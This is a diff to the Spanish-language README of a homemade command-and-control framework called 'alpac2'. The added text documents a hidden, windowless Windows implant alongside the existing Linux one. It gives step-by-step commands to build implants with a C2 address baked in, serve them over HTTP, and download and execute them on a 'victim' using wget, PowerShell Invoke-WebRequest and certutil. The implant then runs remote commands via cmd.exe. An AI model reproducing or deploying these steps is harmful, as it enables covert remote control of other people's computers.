@@ -4,13 +4,78 @@
 
 ```
 Servidor C2 (Ubuntu)          Víctima Linux
-┌──────────────────┐          ┌─────────────────┐
-│  FastAPI server  │◄─────────│  implant_linux  │
-│  SQLite DB       │  HTTP    │  (binario ~5MB) │
-│  Dashboard UI    │          │  sin deps       │
-└──────────────────┘          └─────────────────┘
-        │ WebSocket
-  Navegador (tú)
+┌──────────────────┐          ┌──────────────────────┐
+│  FastAPI server  │◄─────────│  implant_linux_amd64 │
+│  SQLite DB       │  HTTP    │  (binario ~5MB)      │
+│  Dashboard UI    │          │  sin deps            │
+└──────────────────┘          └──────────────────────┘
+        │ WebSocket                    
+  Navegador (tú)               Víctima Windows
+                               ┌──────────────────────┐
+                               │  implant.exe         │
+                               │  (~5MB, sin consola) │
+                               │  sin deps            │
+                               └──────────────────────┘
+```
+
+---
+
+## Estado actual — Componentes verificados
+
+| Componente | Estado | Notas |
+|-----------|--------|-------|
+| Servidor C2 (FastAPI + SQLite) | ✅ Funciona | Ubuntu, puerto 8080 |
+| Dashboard (WebSocket live) | ✅ Funciona | Navegador → `http://IP:8080` |
+| Implant Linux (binario estático) | ✅ Funciona | `implant_linux_amd64`, sin deps |
+| Implant Windows (.exe, sin consola) | ✅ Funciona | `implant_windows_amd64.exe`, sin deps |
+| Pivote / relay | 🔲 Pendiente | Sprint 3 |
+
+---
+
+## Cheat Sheet — Comandos exactos
+
+### Servidor Ubuntu (C2)
+```bash
+# Instalar deps (una sola vez)
+sudo apt update && sudo apt install -y python3 python3-pip python3-venv golang-go
+cd /opt/alpac2 && python3 -m venv venv && source venv/bin/activate
+pip install -r server/requirements.txt
+
+# Arrancar C2
+cd /opt/alpac2 && source venv/bin/activate
+uvicorn server.main:app --host 0.0.0.0 --port 8080
+
+# Servir binarios a víctimas
+cd /opt/alpac2/dist && python3 -m http.server 9090
+```
+
+### Compilar implants (desde Ubuntu, reemplaza IP)
+```bash
+# Linux
+cd /opt/alpac2/implants/linux
+C2_URL=http://TU_IP:8080 bash build.sh
+
+# Windows
+cd /opt/alpac2/implants/windows
+C2_URL=http://TU_IP:8080 bash build.sh
+```
+
+### Víctima Linux
+```bash
+wget http://TU_IP:9090/implant_linux_amd64 -O /tmp/implant
+chmod +x /tmp/implant && /tmp/implant
+```
+
+### Víctima Windows
+```powershell
+# PowerShell
+Invoke-WebRequest http://TU_IP:9090/implant_windows_amd64.exe -OutFile C:\Users\Public\implant.exe
+Start-Process C:\Users\Public\implant.exe
+```
+```cmd
+# CMD
+certutil -urlcache -f http://TU_IP:9090/implant_windows_amd64.exe C:\Users\Public\implant.exe
+C:\Users\Public\implant.exe
 ```
 
 ---
@@ -109,6 +174,63 @@ C2_URL=http://203.0.113.42:8080 C2_KEY=mi_clave_secreta bash build.sh
 
 > **¿Cuándo recompilar?**
 > Cada vez que cambie tu IP pública o la API key. El binario lleva la URL dentro.
+
+---
+
+## PASO 3b — Compilar el implant Windows (.exe) ✅
+
+El `.exe` se compila desde Ubuntu — no necesitas Windows ni mingw.
+Go hace cross-compile nativo con `CGO_ENABLED=0`.
+
+```bash
+cd /opt/alpac2/implants/windows
+
+# Compilar con tu IP pública bakeada
+C2_URL=http://203.0.113.42:8080 bash build.sh
+
+# Produce:
+#   ../../dist/implant_windows_amd64.exe   ← Windows 64-bit (la mayoría)
+#   ../../dist/implant_windows_386.exe     ← Windows 32-bit
+```
+
+Con API key personalizada:
+```bash
+C2_URL=http://203.0.113.42:8080 C2_KEY=mi_clave_secreta bash build.sh
+```
+
+> El `.exe` usa `-H windowsgui` → **no aparece ninguna ventana de consola** al ejecutarse.
+> El implant corre en background invisible para el usuario.
+
+---
+
+## PASO 3c — Ejecutar el implant en la víctima Windows ✅
+
+Transfiere el `.exe` a la víctima Windows por cualquier medio (HTTP, SMB, etc.):
+
+```bash
+# Desde Ubuntu, servir el binario:
+cd /opt/alpac2/dist
+python3 -m http.server 9090
+```
+
+En la víctima Windows, descarga y ejecuta:
+```powershell
+# PowerShell (víctima Windows):
+Invoke-WebRequest http://203.0.113.42:9090/implant_windows_amd64.exe -OutFile C:\Users\Public\implant.exe
+Start-Process C:\Users\Public\implant.exe
+```
+
+O desde cmd:
+```cmd
+certutil -urlcache -f http://203.0.113.42:9090/implant_windows_amd64.exe C:\Users\Public\implant.exe
+C:\Users\Public\implant.exe
+```
+
+El implant:
+- No abre ventana de consola
+- Se registra en el C2 y aparece en el dashboard en segundos
+- Ejecuta comandos vía `cmd.exe /C`
+- **No requiere ninguna instalación en la víctima**
 
 ---
 
@@ -242,15 +364,21 @@ alpac2/
 │       ├── sessions.py   Register, heartbeat, comandos, historial
 │       └── tasks.py      Resultados de tareas, estado
 ├── implants/
-│   └── linux/
-│       ├── implant.go    Implant Go → binario estático
+│   ├── linux/
+│   │   ├── implant.go    Implant Go → binario estático Linux
+│   │   ├── go.mod
+│   │   └── build.sh      Cross-compile desde Ubuntu → amd64 + arm64
+│   └── windows/
+│       ├── implant.go    Implant Go → .exe Windows (sin ventana)
 │       ├── go.mod
-│       └── build.sh      Script de compilación cross-platform
+│       └── build.sh      Cross-compile desde Ubuntu → amd64 + 386
 ├── dashboard/
 │   └── index.html        UI (Vanilla JS + WebSocket, archivo único)
 ├── dist/                 Binarios compilados (generado por build.sh)
 │   ├── implant_linux_amd64
-│   └── implant_linux_arm64
+│   ├── implant_linux_arm64
+│   ├── implant_windows_amd64.exe
+│   └── implant_windows_386.exe
 └── scripts/
     ├── setup.sh          Instala dependencias Python
     └── start.sh          Levanta uvicorn
@@ -278,5 +406,5 @@ alpac2/
 ## Sprints
 
 - [x] Sprint 1 — Servidor + implant Linux (binario estático) + Dashboard
-- [ ] Sprint 2 — Implant Windows (.exe), filtros de UI, mejoras tracker
+- [x] Sprint 2 — Implant Windows (.exe, sin consola, cross-compile desde Ubuntu)
 - [ ] Sprint 3 — Sistema de pivote/relay
